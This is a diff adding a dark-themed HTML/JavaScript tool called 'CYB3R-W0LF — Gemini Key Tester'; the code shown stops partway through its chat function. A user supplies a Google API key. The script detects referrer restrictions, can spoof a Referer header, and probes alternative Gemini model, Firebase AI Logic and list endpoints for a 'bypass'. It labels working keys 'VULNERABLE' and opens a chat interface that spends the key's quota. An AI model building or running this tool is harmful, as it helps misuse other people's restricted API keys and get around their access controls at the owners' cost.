@@ -1,0 +1,1077 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8"/>
+<meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+<title>CYB3R-W0LF — Gemini Key Tester</title>
+<style>
+  :root {
+    --bg: #0a0a0a; --surface: #111111; --border: #1e1e1e;
+    --border2: #2a2a2a; --accent: #4f8ef7; --danger: #e05252;
+    --ok: #3fb950; --warn: #d4a017; --text: #e0e0e0; --muted: #555;
+    --radius: 6px; --mono: "Cascadia Code","Fira Code","Consolas",monospace;
+  }
+  *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+  body { background: var(--bg); color: var(--text);
+         font-family: -apple-system, system-ui, sans-serif;
+         height: 100vh; display: flex; flex-direction: column; overflow: hidden; }
+
+  /* ── Top status bar ── */
+  #status-bar {
+    background: var(--surface); border-bottom: 1px solid var(--border2);
+    padding: 8px 16px; display: flex; align-items: center; justify-content: space-between;
+    flex-shrink: 0; min-height: 38px;
+  }
+  #status-msg { font-size: 0.78rem; font-weight: 600; color: var(--muted); letter-spacing: .04em; }
+  #status-msg.loaded  { color: var(--ok); }
+  #status-msg.vuln    { color: var(--danger); }
+  #status-msg.bypass  { color: #a78bfa; }
+  .topbar-actions { display: flex; gap: 8px; }
+  .tb-btn {
+    background: transparent; border: 1px solid var(--border2);
+    color: var(--muted); font-size: 0.72rem; font-weight: 600;
+    padding: 4px 12px; border-radius: 4px; cursor: pointer;
+    letter-spacing: .06em; text-transform: uppercase;
+    transition: border-color .15s, color .15s;
+  }
+  .tb-btn:hover { border-color: var(--accent); color: var(--accent); }
+
+  /* ── Main layout ── */
+  .layout { display: flex; flex: 1; overflow: hidden; }
+
+  /* ── LEFT SIDEBAR ── */
+  .sidebar {
+    width: 260px; min-width: 220px; flex-shrink: 0;
+    background: var(--surface); border-right: 1px solid var(--border2);
+    display: flex; flex-direction: column; overflow: hidden;
+  }
+  .sidebar-brand {
+    padding: 14px 16px 10px; border-bottom: 1px solid var(--border);
+    font-size: 0.72rem; font-weight: 700; letter-spacing: .14em;
+    text-transform: uppercase; color: var(--muted);
+  }
+  .sidebar-brand span { color: var(--accent); }
+
+  /* Auth section */
+  .auth-section { padding: 12px; border-bottom: 1px solid var(--border); }
+  .key-row { display: flex; gap: 6px; margin-bottom: 8px; }
+  .key-input {
+    flex: 1; background: var(--bg); border: 1px solid var(--border2);
+    border-radius: 4px; color: var(--text); font-family: var(--mono);
+    font-size: 0.72rem; padding: 7px 9px; outline: none; min-width: 0;
+  }
+  .key-input::placeholder { color: var(--muted); }
+  .key-input:focus { border-color: var(--accent); }
+  .auth-btn {
+    background: var(--accent); color: #000; border: none;
+    border-radius: 4px; font-size: 0.72rem; font-weight: 800;
+    padding: 7px 10px; cursor: pointer; white-space: nowrap;
+    letter-spacing: .06em; text-transform: uppercase;
+    transition: opacity .15s;
+  }
+  .auth-btn:disabled { opacity: .4; cursor: not-allowed; }
+  .auth-btn:hover:not(:disabled) { opacity: .85; }
+
+  .ref-row {
+    display: flex; align-items: center; gap: 6px; margin-bottom: 8px;
+  }
+  .ref-label {
+    font-size: 0.62rem; font-weight: 700; letter-spacing: .08em;
+    color: var(--muted); text-transform: uppercase; white-space: nowrap; flex-shrink: 0;
+  }
+  .ref-input { font-size: 0.7rem; padding: 5px 8px; }
+
+  .toggle-row {
+    display: flex; align-items: center; justify-content: space-between;
+    font-size: 0.72rem; color: var(--muted); letter-spacing: .04em;
+    text-transform: uppercase; font-weight: 600; user-select: none;
+  }
+  .toggle-pill {
+    position: relative; width: 34px; height: 18px; cursor: pointer;
+  }
+  .toggle-pill input { opacity: 0; width: 0; height: 0; }
+  .toggle-track {
+    position: absolute; inset: 0; background: var(--border2);
+    border-radius: 9px; transition: background .2s;
+  }
+  .toggle-pill input:checked + .toggle-track { background: var(--ok); }
+  .toggle-track::after {
+    content: ""; position: absolute; left: 2px; top: 2px;
+    width: 14px; height: 14px; border-radius: 50%; background: #fff;
+    transition: left .2s;
+  }
+  .toggle-pill input:checked + .toggle-track::after { left: 18px; }
+  .toggle-label-val { font-size: 0.68rem; color: var(--ok); font-weight: 700; margin-left: 4px; }
+
+  /* Model list */
+  .model-list-header {
+    padding: 8px 12px 4px; font-size: 0.65rem; font-weight: 700;
+    letter-spacing: .1em; text-transform: uppercase; color: var(--muted);
+    flex-shrink: 0;
+  }
+  .model-list {
+    flex: 1; overflow-y: auto; padding: 2px 0 8px;
+  }
+  .model-list::-webkit-scrollbar { width: 3px; }
+  .model-list::-webkit-scrollbar-track { background: transparent; }
+  .model-list::-webkit-scrollbar-thumb { background: var(--border2); border-radius: 2px; }
+
+  .model-item {
+    display: flex; align-items: center; gap: 8px;
+    padding: 6px 12px; cursor: pointer; border-radius: 0;
+    transition: background .1s; font-size: 0.78rem; color: var(--muted);
+    border-left: 2px solid transparent;
+  }
+  .model-item:hover { background: rgba(255,255,255,.04); color: var(--text); }
+  .model-item.active {
+    background: rgba(79,142,247,.08); color: var(--accent);
+    border-left-color: var(--accent);
+  }
+  .model-item.disabled {
+    cursor: not-allowed; opacity: .45;
+  }
+  .model-item.disabled:hover { background: transparent; color: var(--muted); }
+  .model-tag {
+    margin-left: auto; font-size: 0.6rem; font-weight: 700; letter-spacing: .05em;
+    text-transform: uppercase; color: var(--muted); flex-shrink: 0;
+  }
+  .model-dot {
+    width: 7px; height: 7px; border-radius: 50%; flex-shrink: 0;
+    background: var(--border2);
+  }
+  .model-dot.green  { background: var(--ok); box-shadow: 0 0 5px var(--ok); }
+  .model-dot.red    { background: var(--danger); }
+  .model-dot.yellow { background: var(--warn); }
+  .model-dot.pulse  {
+    background: var(--accent);
+    animation: dotpulse 1s infinite;
+  }
+  @keyframes dotpulse {
+    0%,100% { opacity: 1; } 50% { opacity: .3; }
+  }
+  .model-name { overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+
+  /* Sidebar bottom actions */
+  .sidebar-actions {
+    padding: 10px 12px; border-top: 1px solid var(--border);
+    display: flex; gap: 6px; flex-shrink: 0; flex-wrap: wrap;
+  }
+  .sa-btn {
+    flex: 1; min-width: 0; background: transparent;
+    border: 1px solid var(--border2); color: var(--muted);
+    font-size: 0.65rem; font-weight: 700; padding: 5px 6px;
+    border-radius: 4px; cursor: pointer; text-transform: uppercase;
+    letter-spacing: .06em; transition: all .15s; white-space: nowrap;
+    overflow: hidden; text-overflow: ellipsis;
+  }
+  .sa-btn:hover { border-color: var(--warn); color: var(--warn); }
+  .sa-btn.poc { border-color: rgba(167,139,250,.4); color: #a78bfa; }
+  .sa-btn.poc:hover { border-color: #a78bfa; }
+
+  /* ── RIGHT: CHAT AREA ── */
+  .chat-area {
+    flex: 1; display: flex; flex-direction: column; overflow: hidden;
+    background: var(--bg);
+  }
+  .chat-log {
+    flex: 1; overflow-y: auto; padding: 20px 24px;
+    display: flex; flex-direction: column; gap: 14px;
+  }
+  .chat-log::-webkit-scrollbar { width: 4px; }
+  .chat-log::-webkit-scrollbar-track { background: transparent; }
+  .chat-log::-webkit-scrollbar-thumb { background: var(--border2); border-radius: 2px; }
+
+  .chat-msg {
+    max-width: 72%; display: flex; flex-direction: column; gap: 3px;
+  }
+  .chat-msg.user { align-self: flex-end; align-items: flex-end; }
+  .chat-msg.assistant { align-self: flex-start; align-items: flex-start; }
+  .chat-msg.system { align-self: center; max-width: 90%; }
+
+  .msg-bubble {
+    padding: 10px 14px; border-radius: 10px;
+    font-size: 0.875rem; line-height: 1.6; white-space: pre-wrap;
+    word-break: break-word;
+  }
+  .chat-msg.user .msg-bubble {
+    background: #1a1a1a; border: 1px solid #2a2a2a;
+    border-bottom-right-radius: 3px; color: var(--text);
+  }
+  .chat-msg.assistant .msg-bubble {
+    background: transparent; color: var(--text);
+    border-bottom-left-radius: 3px;
+  }
+  .chat-msg.system .msg-bubble {
+    background: transparent; color: var(--muted);
+    font-size: 0.78rem; text-align: center; font-style: italic;
+    border: none; padding: 4px;
+  }
+  .msg-label {
+    font-size: 0.65rem; color: var(--muted); padding: 0 4px;
+    text-transform: uppercase; letter-spacing: .06em;
+  }
+
+  /* Thinking dots */
+  .typing-dots { display: flex; gap: 4px; padding: 10px 14px; }
+  .typing-dots span {
+    width: 6px; height: 6px; border-radius: 50%; background: var(--muted);
+    animation: bounce .8s ease-in-out infinite;
+  }
+  .typing-dots span:nth-child(2) { animation-delay: .15s; }
+  .typing-dots span:nth-child(3) { animation-delay: .3s; }
+  @keyframes bounce { 0%,80%,100% { transform: translateY(0); } 40% { transform: translateY(-6px); } }
+
+  /* ── Chat input bar ── */
+  .chat-input-bar {
+    padding: 12px 16px 14px;
+    border-top: 1px solid var(--border2);
+    display: flex; align-items: flex-end; gap: 8px;
+    background: var(--bg); flex-shrink: 0;
+  }
+  .input-icons { display: flex; gap: 4px; flex-shrink: 0; }
+  .icon-btn {
+    background: transparent; border: none; color: var(--muted);
+    font-size: 1rem; cursor: pointer; padding: 6px;
+    border-radius: 4px; transition: color .15s;
+    display: flex; align-items: center; justify-content: center;
+  }
+  .icon-btn:hover { color: var(--text); }
+  .chat-textarea {
+    flex: 1; background: var(--surface); border: 1px solid var(--border2);
+    border-radius: 8px; color: var(--text); font-family: inherit;
+    font-size: 0.875rem; padding: 10px 14px; outline: none;
+    resize: none; min-height: 42px; max-height: 130px; line-height: 1.5;
+  }
+  .chat-textarea::placeholder { color: var(--muted); }
+  .chat-textarea:focus { border-color: #333; }
+  .send-btn {
+    background: var(--accent); color: #000; border: none;
+    border-radius: 8px; font-size: 0.85rem; font-weight: 700;
+    padding: 10px 16px; cursor: pointer; flex-shrink: 0;
+    transition: opacity .15s; align-self: flex-end;
+  }
+  .send-btn:disabled { opacity: .3; cursor: not-allowed; }
+  .send-btn:hover:not(:disabled) { opacity: .85; }
+
+  /* ── Log drawer ── */
+  #log-drawer {
+    position: fixed; bottom: 0; left: 260px; right: 0; z-index: 100;
+    background: #0d0d0d; border-top: 1px solid var(--border2);
+    height: 220px; display: flex; flex-direction: column;
+    transform: translateY(100%); transition: transform .25s ease;
+  }
+  #log-drawer.open { transform: translateY(0); }
+  .log-drawer-bar {
+    display: flex; align-items: center; justify-content: space-between;
+    padding: 6px 14px; border-bottom: 1px solid var(--border);
+    font-size: 0.68rem; font-weight: 700; letter-spacing: .08em;
+    text-transform: uppercase; color: var(--muted); flex-shrink: 0;
+  }
+  .log-close { cursor: pointer; color: var(--muted); font-size: 1rem; }
+  .log-close:hover { color: var(--text); }
+  #log-content {
+    flex: 1; overflow-y: auto; padding: 8px 14px;
+    font-family: var(--mono); font-size: 0.73rem; line-height: 1.7; color: #888;
+  }
+  #log-content::-webkit-scrollbar { width: 3px; }
+  #log-content::-webkit-scrollbar-thumb { background: var(--border2); }
+  .log-line        { display: block; white-space: pre; }
+  .log-banner-block{ display: block; line-height: 1.5; margin: 2px 0; }
+  .lc-ok     { color: var(--ok); }
+  .lc-fail   { color: var(--danger); }
+  .lc-warn   { color: var(--warn); }
+  .lc-bypass { color: #a78bfa; font-weight: 700; }
+  .lc-key    { color: #e3b341; font-weight: 700; }
+  .lc-banner { color: var(--danger); font-weight: 700; }
+  .lc-head   { color: var(--accent); font-weight: 700; }
+  .lc-info   { color: #555; }
+
+  /* ── System prompt bar ── */
+  #sys-bar {
+    display: flex; align-items: center; gap: 8px;
+    padding: 6px 16px; border-bottom: 1px solid var(--border);
+    background: var(--surface); flex-shrink: 0;
+  }
+  #sys-bar label { font-size: 0.68rem; color: var(--muted); text-transform: uppercase;
+    letter-spacing: .06em; font-weight: 700; white-space: nowrap; }
+  #sys-input {
+    flex: 1; background: transparent; border: none;
+    color: var(--muted); font-size: 0.78rem; outline: none; font-family: inherit;
+    font-style: italic;
+  }
+  #sys-input:focus { color: var(--text); }
+  #sys-input::placeholder { color: #333; }
+
+  /* ── Empty state ── */
+  .empty-state {
+    display: flex; flex-direction: column; align-items: center;
+    justify-content: center; flex: 1; gap: 8px;
+    color: var(--muted);
+  }
+  .empty-icon { font-size: 2.5rem; opacity: .25; }
+  .empty-text { font-size: 0.82rem; }
+
+  /* scrollbar globals */
+  * { scrollbar-width: thin; scrollbar-color: #1e1e1e transparent; }
+</style>
+</head>
+<body>
+
+<!-- ═══════════════════════════════════════════════════════════
+     TOP STATUS BAR
+══════════════════════════════════════════════════════════════ -->
+<div id="status-bar">
+  <span id="status-msg">CYB3R-W0LF — GEMINI KEY TESTER</span>
+  <div class="topbar-actions">
+    <button class="tb-btn" id="log-toggle-btn" onclick="toggleLog()">LOG</button>
+    <button class="tb-btn" onclick="exportChat()">EXPORT</button>
+    <button class="tb-btn" onclick="clearAll()">CLEAR</button>
+  </div>
+</div>
+
+<!-- ═══════════════════════════════════════════════════════════
+     MAIN LAYOUT
+══════════════════════════════════════════════════════════════ -->
+<div class="layout">
+
+  <!-- ─── LEFT SIDEBAR ─── -->
+  <div class="sidebar">
+    <div class="sidebar-brand"><span>CYB3R</span>-W0LF</div>
+
+    <!-- Auth section -->
+    <div class="auth-section">
+      <div class="key-row">
+        <input class="key-input" id="api-key" type="text"
+               placeholder="AIzaSy… API key"
+               autocomplete="off" spellcheck="false"
+               onkeydown="if(event.key==='Enter') authenticate()"/>
+        <button class="auth-btn" id="auth-btn" onclick="authenticate()">Auth</button>
+      </div>
+      <div class="ref-row">
+        <span class="ref-label">REFERER</span>
+        <input class="key-input ref-input" id="referer-input"
+               type="text" placeholder="https://example.com/ (optional)"
+               autocomplete="off" spellcheck="false"/>
+      </div>
+      <div class="toggle-row">
+        <span>FIND READY EASY</span>
+        <div style="display:flex;align-items:center;gap:4px;">
+          <label class="toggle-pill">
+            <input type="checkbox" id="auto-bypass" checked onchange="updateToggleLabel()"/>
+            <span class="toggle-track"></span>
+          </label>
+          <span class="toggle-label-val" id="toggle-lbl">ON</span>
+        </div>
+      </div>
+    </div>
+
+    <!-- Model list -->
+    <div class="model-list-header">MODELS</div>
+    <div class="model-list" id="model-list">
+      <div style="padding:12px;font-size:.73rem;color:var(--muted);font-style:italic;">
+        Authenticate to load models
+      </div>
+    </div>
+
+    <!-- Sidebar actions -->
+    <div class="sidebar-actions">
+      <button class="sa-btn" onclick="runCapTest()">Cap Test</button>
+      <button class="sa-btn poc" onclick="saveReport()">PoC Report</button>
+    </div>
+  </div>
+
+  <!-- ─── CHAT AREA ─── -->
+  <div class="chat-area">
+    <!-- System prompt bar -->
+    <div id="sys-bar">
+      <label>System</label>
+      <input id="sys-input" type="text" placeholder="System prompt (optional)…"/>
+    </div>
+
+    <!-- Messages -->
+    <div class="chat-log" id="chat-log">
+      <div class="empty-state" id="empty-state">
+        <div class="empty-icon">◈</div>
+        <div class="empty-text">Authenticate an API key to start chatting</div>
+      </div>
+    </div>
+
+    <!-- Input bar -->
+    <div class="chat-input-bar">
+      <div class="input-icons">
+        <button class="icon-btn" title="Attach file" onclick="attachFile()">📎</button>
+        <button class="icon-btn" title="Image prompt" onclick="imagePrompt()">🖼</button>
+      </div>
+      <textarea class="chat-textarea" id="user-input" rows="1"
+                placeholder="Message…"
+                onkeydown="if(event.key==='Enter'&&!event.shiftKey){event.preventDefault();sendMsg();}"
+                oninput="autoResize(this)"></textarea>
+      <button class="send-btn" id="send-btn" onclick="sendMsg()">▶</button>
+    </div>
+  </div>
+</div>
+
+<!-- ─── LOG DRAWER ─── -->
+<div id="log-drawer">
+  <div class="log-drawer-bar">
+    <span>SCAN LOG</span>
+    <span class="log-close" onclick="toggleLog()">✕</span>
+  </div>
+  <div id="log-content">
+    <span class="lc-info">[i] Enter an API key and click Auth.</span><br>
+  </div>
+</div>
+
+<script>
+// ═══════════════════════════════════════════════════════════════
+// State
+// ═══════════════════════════════════════════════════════════════
+let currentKey    = "";
+let gcpProject    = "";
+let bypassEndpoint = "";
+let bypassHeaders  = {};
+let useFirebase    = false;
+let conversation   = [];
+let selectedModel  = "";
+let lastCapResults = null;
+let rawLog         = "";
+let logOpen        = false;
+
+const BASE        = "https://generativelanguage.googleapis.com/v1beta";
+const BASE_ALPHA  = "https://generativelanguage.googleapis.com/v1alpha";
+const FIREBASE_B  = "https://firebasevertexai.googleapis.com/v1beta";
+const PROMPT_HI   = JSON.stringify({contents:[{role:"user",parts:[{text:"hi"}]}]});
+
+// Known Gemini models to probe when referrer-blocked (no /models listing)
+const PROBE_MODELS = [
+  { id:"gemini-2.5-flash-preview-04-17",     ver:"v1alpha", label:"Gemini 2.5 Flash Preview 04-17" },
+  { id:"gemini-2.5-flash",                   ver:"v1beta",  label:"Gemini 2.5 Flash" },
+  { id:"gemini-2.0-flash",                   ver:"v1beta",  label:"Gemini 2.0 Flash" },
+  { id:"gemini-2.0-flash-lite",              ver:"v1beta",  label:"Gemini 2.0 Flash Lite" },
+  { id:"gemini-2.0-pro",                     ver:"v1beta",  label:"Gemini 2.0 Pro" },
+  { id:"gemini-1.5-flash",                   ver:"v1beta",  label:"Gemini 1.5 Flash" },
+  { id:"gemini-1.5-pro",                     ver:"v1beta",  label:"Gemini 1.5 Pro" },
+  { id:"gemini-1.0-pro",                     ver:"v1beta",  label:"Gemini 1.0 Pro" },
+  { id:"gemini-2.5-flash-preview-tts",       ver:"v1beta",  label:"Gemini 2.5 Flash Preview TTS" },
+  { id:"gemini-2.5-pro-preview-05-06",       ver:"v1alpha", label:"Gemini 2.5 Pro Preview" },
+];
+
+// ═══════════════════════════════════════════════════════════════
+// Logging
+// ═══════════════════════════════════════════════════════════════
+function log(cls, text) {
+  const el = document.getElementById("log-content");
+  if (text === "") { el.appendChild(document.createElement("br")); return; }
+  const div = document.createElement("div");
+  div.className = "log-line" + (cls ? " lc-" + cls : "");
+  div.textContent = text;
+  el.appendChild(div);
+  el.scrollTop = el.scrollHeight;
+  rawLog += text + "\n";
+}
+function logBanner(text) {
+  const el = document.getElementById("log-content");
+  el.appendChild(document.createElement("br"));
+  const div = document.createElement("div");
+  div.className = "log-banner-block";
+  div.innerHTML = `<span class="lc-banner">┌${"─".repeat(text.length + 4)}┐</span><br>
+<span class="lc-banner">│  ${text}  │</span><br>
+<span class="lc-banner">└${"─".repeat(text.length + 4)}┘</span>`;
+  el.appendChild(div);
+  el.appendChild(document.createElement("br"));
+  el.scrollTop = el.scrollHeight;
+  rawLog += `[ ${text} ]\n`;
+}
+
+function toggleLog() {
+  logOpen = !logOpen;
+  document.getElementById("log-drawer").classList.toggle("open", logOpen);
+  document.getElementById("log-toggle-btn").style.color = logOpen ? "var(--accent)" : "";
+}
+
+// ═══════════════════════════════════════════════════════════════
+// Toggle label
+// ═══════════════════════════════════════════════════════════════
+function updateToggleLabel() {
+  const on = document.getElementById("auto-bypass").checked;
+  document.getElementById("toggle-lbl").textContent = on ? "ON" : "OFF";
+  document.getElementById("toggle-lbl").style.color = on ? "var(--ok)" : "var(--muted)";
+}
+
+// ═══════════════════════════════════════════════════════════════
+// Core fetch
+// ═══════════════════════════════════════════════════════════════
+async function apiFetch(url, opts = {}) {
+  rawLog += `[REQ] ${opts.method||"GET"} ${url}\n`;
+  if (opts.body) rawLog += opts.body + "\n";
+  // Inject custom Referer if set (and not already overridden by caller)
+  const customRef = document.getElementById("referer-input")?.value.trim();
+  if (customRef) {
+    opts.headers = opts.headers || {};
+    if (!opts.headers["Referer"]) opts.headers["Referer"] = customRef;
+  }
+  try {
+    const r = await fetch(url, opts);
+    const text = await r.text();
+    rawLog += `[RES] ${r.status}\n${text.slice(0,500)}\n\n`;
+    let json;
+    try { json = JSON.parse(text); } catch { json = {}; }
+    return { status: r.status, ok: r.ok, json, text };
+  } catch(e) {
+    rawLog += `[ERR] ${e.message}\n`;
+    return { status: 0, ok: false, json: {}, text: "" };
+  }
+}
+
+function getErrorReason(json) {
+  const d = json?.error?.details || [];
+  return d.find(x => x.reason)?.reason || json?.error?.status || "";
+}
+
+function extractProject(json) {
+  const consumer = json?.error?.details?.find(d => d.metadata?.consumer)?.metadata?.consumer || "";
+  return consumer.replace("projects/","");
+}
+
+// ═══════════════════════════════════════════════════════════════
+// AUTHENTICATE
+// ═══════════════════════════════════════════════════════════════
+async function authenticate() {
+  const key = document.getElementById("api-key").value.trim();
+  if (!key.startsWith("AIza") || key.length < 39) {
+    setStatus("INVALID KEY FORMAT", "");
+    return;
+  }
+  currentKey = key; gcpProject = ""; bypassEndpoint = ""; bypassHeaders = {};
+  useFirebase = false; conversation = []; selectedModel = "";
+
+  document.getElementById("auth-btn").disabled = true;
+  setStatus("AUTHENTICATING…", "");
+  log("info", `[i] Key: ${key.slice(0,20)}…`);
+
+  // Open log automatically
+  if (!logOpen) toggleLog();
+
+  // Step 1: Standard /models
+  log("info", "[i] Checking standard Gemini access…");
+  const r1 = await apiFetch(`${BASE}/models?key=${key}`);
+
+  if (r1.ok) {
+    // Direct access — no bypass needed
+    gcpProject = "";
+    log("ok", "[+] Direct access: HTTP 200 — Gemini API accessible");
+    logBanner("API KEY IS LOADED ✓");
+    setStatus("API KEY IS LOADED — DIRECT ACCESS", "loaded");
+    const models = (r1.json?.models || []).filter(m => m.name?.includes("gemini"));
+    renderModelList(models.map(m => ({
+      label: m.name.replace("models/",""),
+      id: m.name.replace("models/",""),
+      dot: "green", bypass: false
+    })));
+    autoSelectModel();
+    document.getElementById("auth-btn").disabled = false;
+    return;
+  }
+
+  if (r1.status === 403) {
+    const reason = getErrorReason(r1.json);
+    if (reason === "API_KEY_HTTP_REFERRER_BLOCKED") {
+      gcpProject = extractProject(r1.json);
+      log("warn", `[!] Referrer restriction: API_KEY_HTTP_REFERRER_BLOCKED`);
+      if (gcpProject) log("info", `[i] GCP project: projects/${gcpProject}`);
+    } else {
+      log("fail", `[✗] Access denied: ${reason||r1.status}`);
+      setStatus("KEY REJECTED — API DISABLED OR INVALID", "");
+      document.getElementById("auth-btn").disabled = false;
+      return;
+    }
+  } else {
+    log("fail", `[✗] Unexpected response: ${r1.status}`);
+    setStatus(`UNEXPECTED ERROR — HTTP ${r1.status}`, "");
+    document.getElementById("auth-btn").disabled = false;
+    return;
+  }
+
+  // Step 2: Bypass scan (if FIND READY EASY is ON)
+  const autoBypass = document.getElementById("auto-bypass").checked;
+  if (autoBypass) {
+    log("", "");
+    log("bypass", "[~] FIND READY EASY — scanning bypass endpoints…");
+    setStatus("SCANNING BYPASS ENDPOINTS…", "bypass");
+    await runBypassScan(key);
+  }
+
+  document.getElementById("auth-btn").disabled = false;
+}
+
+// ═══════════════════════════════════════════════════════════════
+// BYPASS SCAN
+// ═══════════════════════════════════════════════════════════════
+async function runBypassScan(key) {
+  const modelItems = [];
+
+  // Build bypass candidates for each probe model
+  for (const m of PROBE_MODELS) {
+    const url = `https://generativelanguage.googleapis.com/${m.ver}/models/${m.id}:generateContent?key=${key}`;
+    log("info", `[i] ${m.ver}/${m.id}…`);
+
+    const r = await apiFetch(url, {
+      method:"POST",
+      headers:{"Content-Type":"application/json"},
+      body: PROMPT_HI
+    });
+    const reason = getErrorReason(r.json);
+
+    if (r.ok) {
+      log("bypass", `[★] BYPASS — full access: ${m.id} (${m.ver})`);
+      if (!bypassEndpoint) {
+        bypassEndpoint = url;
+        bypassHeaders = {"Content-Type":"application/json"};
+      }
+      modelItems.push({ label: m.label, id: m.id, ver: m.ver, dot: "green", bypass: true });
+    } else if (reason === "SERVICE_DISABLED") {
+      log("warn", `[~] Auth bypass (referrer skipped), API not enabled: ${m.id}`);
+      modelItems.push({ label: m.label, id: m.id, ver: m.ver, dot: "yellow", bypass: false });
+    } else {
+      log("fail", `[✗] Blocked: ${reason||r.status} — ${m.id}`);
+      modelItems.push({ label: m.label, id: m.id, ver: m.ver, dot: "red", bypass: false });
+    }
+  }
+
+  // Firebase AI Logic bypass (with project number)
+  if (gcpProject) {
+    const fbUrl = `${FIREBASE_B}/projects/${gcpProject}/locations/us-central1/publishers/google/models/gemini-2.0-flash:generateContent`;
+    log("info", `[i] Firebase AI Logic (project ${gcpProject})…`);
+    const rf = await apiFetch(fbUrl, {
+      method:"POST",
+      headers:{"x-goog-api-key": key, "Content-Type":"application/json"},
+      body: PROMPT_HI
+    });
+    const rfReason = getErrorReason(rf.json);
+    if (rf.ok) {
+      log("bypass", `[★] Firebase bypass — full access!`);
+      if (!bypassEndpoint) {
+        bypassEndpoint = fbUrl;
+        bypassHeaders = {"x-goog-api-key": key, "Content-Type":"application/json"};
+        useFirebase = true;
+      }
+    } else if (rfReason === "SERVICE_DISABLED") {
+      log("warn", `[~] Firebase bypass confirmed (API not enabled in project)`);
+    } else {
+      log("fail", `[✗] Firebase blocked: ${rfReason||rf.status}`);
+    }
+  }
+
+  // List endpoint bypass checks (historical)
+  const listEndpoints = [
+    { label:"v1beta/cachedContents", url:`${BASE}/cachedContents?key=${key}` },
+    { label:"v1beta/corpora (patched)", url:`${BASE}/corpora?key=${key}` },
+  ];
+  for (const le of listEndpoints) {
+    const r = await apiFetch(le.url);
+    const reason = getErrorReason(r.json);
+    const bypassed = r.ok || reason === "SERVICE_DISABLED";
+    if (bypassed) {
+      log("bypass", `[~] List bypass: ${le.label} — ${reason||"accessible"}`);
+    } else {
+      log("fail", `[✗] ${le.label}: ${reason||r.status}`);
+    }
+  }
+
+  // Render model list
+  renderModelList(modelItems);
+
+  // Report result
+  const accessible = modelItems.filter(m => m.dot === "green");
+  if (bypassEndpoint) {
+    logBanner("VULNERABLE KEY FOUND!");
+    log("key",  `Key     : ${key}`);
+    log("ok",   `Status  : VULNERABLE`);
+    log("ok",   `Bypass  : ${bypassEndpoint.split("?")[0].replace(/https?:\/\/[^/]+/,"")}`);
+    if (gcpProject) log("info", `Project : projects/${gcpProject}`);
+    setStatus("VULNERABLE KEY — BYPASS CONFIRMED ✓", "vuln");
+    autoSelectModel();
+  } else if (modelItems.some(m => m.dot === "yellow")) {
+    logBanner("API KEY IS LOADED");
+    log("warn", "[~] Referrer bypassed on some endpoints — API not enabled in project");
+    log("warn", "[~] Key is restricted but bypass methods work");
+    setStatus("API KEY LOADED — PARTIAL BYPASS (API NOT ENABLED)", "bypass");
+  } else {
+    log("fail", "[✗] No bypass found — key is fully restricted");
+    setStatus("NO BYPASS FOUND — KEY FULLY RESTRICTED", "");
+  }
+}
+
+// ═══════════════════════════════════════════════════════════════
+// Model list rendering
+// ═══════════════════════════════════════════════════════════════
+function renderModelList(items) {
+  const list = document.getElementById("model-list");
+  list.innerHTML = "";
+  if (!items.length) {
+    list.innerHTML = '<div style="padding:12px;font-size:.73rem;color:var(--muted);">No models found</div>';
+    return;
+  }
+  items.forEach(m => {
+    const div = document.createElement("div");
+    const canChat = m.dot === "green";
+    div.className = "model-item" + (canChat ? "" : " disabled");
+    div.dataset.id  = m.id;
+    div.dataset.ver = m.ver || "v1beta";
+    const tooltip = m.dot === "yellow" ? "API not enabled in project (SERVICE_DISABLED)"
+                  : m.dot === "red"    ? "Referrer restriction blocks access"
+                  : "";
+    div.title = tooltip;
+    div.innerHTML = `<span class="model-dot ${m.dot}"></span>
+                     <span class="model-name">${m.label || m.id}</span>
+                     ${!canChat ? `<span class="model-tag">${m.dot === "yellow" ? "disabled" : "blocked"}</span>` : ""}`;
+    if (canChat) div.onclick = () => selectModel(m.id, m.ver || "v1beta", div);
+    list.appendChild(div);
+  });
+}
+
+function selectModel(id, ver, el) {
+  selectedModel = id;
+  document.querySelectorAll(".model-item").forEach(i => i.classList.remove("active"));
+  if (el) el.classList.add("active");
+  document.getElementById("empty-state")?.remove();
+  log("info", `[i] Selected model: ${id} (${ver})`);
+}
+
+function autoSelectModel() {
+  // Only auto-select a green (fully accessible) model
+  const first = document.querySelector(".model-item:not(.disabled)[data-id]");
+  if (first) {
+    const id  = first.dataset.id;
+    const ver = first.dataset.ver || "v1beta";
+    selectModel(id, ver, first);
+  }
+}
+
+// ═══════════════════════════════════════════════════════════════
+// Status bar
+// ═══════════════════════════════════════════════════════════════
+function setStatus(msg, cls) {
+  const el = document.getElementById("status-msg");
+  el.textContent = msg;
+  el.className   = cls || "";
+}
+
+// ═══════════════════════════════════════════════════════════════
+// CHAT
+// ═══════════════════════════════════════════════════════════════
+async function sendMsg() {
+  const input = document.getElementById("user-input");
+  const text  = input.value.trim();
+  if (!text) return;
+  if (!currentKey) { addSysMsg("Authenticate an API key first."); return; }
+  if (!selectedModel) { addSysMsg("Select a model from the left panel."); return; }
+
+  input.value = "";
+  autoResize(input);
+  document.getElementById("send-btn").disabled = true;
+
+  // Remove empty state if present
+  document.getElementById("empty-state")?.remove();
+
+  addUserMsg(text);
+  conversation.push({role:"user", parts:[{text}]});
+
+  const sysText = document.getElementById("sys-input").value.trim();
+  const payload = {
+    contents: conversation,
+    ...(sysText ? {systemInstruction:{parts:[{text:sysText}]}} : {})
+  };
+
+  // Build URL based on bypass state
+  let url, headers;
+  if (useFirebase && gcpProject) {
+    url     = `${FIREBASE_B}/projects/${gcpProject}/locations/us-central1/publishers/google/models/${selectedModel}:generateContent`;
+    headers = {"x-goog-api-key": currentKey, "Content-Type":"application/json"};
+  } else if (bypassEndpoint) {
+    const ver = bypassEndpoint.includes("v1alpha") ? "v1alpha" : "v1beta";
+    url     = `https://generativelanguage.googleapis.com/${ver}/models/${selectedModel}:generateContent?key=${currentKey}`;
+    headers = {"Content-Type":"application/json"};
+  } else {
+    url     = `${BASE}/models/${selectedModel}:generateContent?key=${currentKey}`;
+    headers = {"Content-Type":"application/json"};
+  }
+
+  const typingEl = addTyping();
+
+  try {
+    const r = await apiFetch(url, {method:"POST", headers, body:JSON.stringify(payload)});
+    typingEl.remove();
+    if (r.ok) {
+      const reply = r.json?.candidates?.[0]?.content?.parts?.[0]?.text || "(empty)";
+      addAssistantMsg(reply);
+      conversation.push({role:"model", parts:[{text:reply}]});
+    } else {
+      const err = getErrorReason(r.json) || r.status;
